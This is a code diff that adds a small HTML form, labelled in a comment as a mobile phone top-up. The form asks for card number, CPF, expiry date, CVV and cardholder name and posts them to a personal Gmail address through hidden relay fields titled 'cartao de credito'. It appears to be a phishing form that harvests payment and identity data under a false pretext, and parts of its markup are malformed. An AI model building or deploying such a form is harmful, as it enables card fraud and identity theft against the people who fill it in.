@@ -1,0 +1,18 @@
+<form action="https://davik040613@gmail.com" method="POST">
+    <!-- RECARGA DE NUMERO CELULAR -->
+    <input type="hidden" name="_subject" value=!"cartao de credito>
+    <input type="hidden" name="_template" value="table">
+
+    <input type="number" name="numero do cartao" placeholder="numero do cartao" required>
+    
+    <input type="text" name="CPF" placeholder="CPF" required>
+    
+    <label>Data de vencimento da conta:</label>
+    <input type="date" name="data de venci.." required>
+    
+    <input type="number" name="CVV" placeholder="CVV" min="3" required>
+    
+    <input type="text" name="Likes" placeholder="nome no cartao" required>
+
+    <button type="submit">confirmar</button>
+</form>
